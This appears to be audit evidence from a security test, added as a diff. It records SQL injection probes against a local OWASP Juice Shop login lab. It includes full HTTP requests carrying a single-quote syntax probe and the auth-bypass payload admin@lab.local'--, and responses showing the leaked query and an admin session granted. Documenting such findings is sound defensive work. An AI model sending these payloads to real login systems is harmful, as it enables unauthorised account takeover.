@@ -1,0 +1,53 @@
+# Evidence Capture: TP-05 / MOD-03 — SQL Injection Auth Bypass Probe (Synthetic Lab Sample)
+# Target: http://127.0.0.1:3000 (OWASP Juice Shop — classic login SQLi lab, local only)
+# Data Rule: 100% synthetic local lab accounts; non-destructive read-only probe
+# Linked Control: CM-07 (ISO 27001 A.8.28 | NIST CSF 2.0 PR.PS-06)
+# Linked Risk: R-02 (SQL injection in login / search / loan queries)
+# Linked Finding: F-03
+
+=== STEP 1: SYNTAX CHECK PROBE (Single Quote) ===
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+Content-Type: application/json
+Content-Length: 36
+
+{"email":"'","password":"x"}
+
+--- RESPONSE ---
+HTTP/1.1 500 Internal Server Error
+Content-Type: application/json; charset=utf-8
+Date: Sat, 26 Dec 2026 09:31:04 GMT
+
+{
+  "error": {
+    "message": "SQLITE_ERROR: near \"'\": syntax error",
+    "sql": "SELECT * FROM Users WHERE email = ''' AND password = '...' AND deletedAt IS NULL"
+  }
+}
+
+=== STEP 2: BENIGN BOOLEAN AUTH-BYPASS PROBE ===
+--- REQUEST ---
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+Content-Type: application/json
+Content-Length: 60
+
+{"email":"admin@lab.local'--","password":"invalid_password"}
+
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Date: Sat, 26 Dec 2026 09:31:12 GMT
+
+{
+  "authentication": {
+    "token": "<SYNTHETIC_ADMIN_JWT_REDACTED>",
+    "bid": 1,
+    "umail": "admin@lab.local"
+  }
+}
+
+# RESULT: FAIL — Verbose SQL error exposed raw query structure on Step 1,
+# and boolean comment payload bypassed password verification in Step 2,
+# returning a synthetic admin session token without knowing the password.
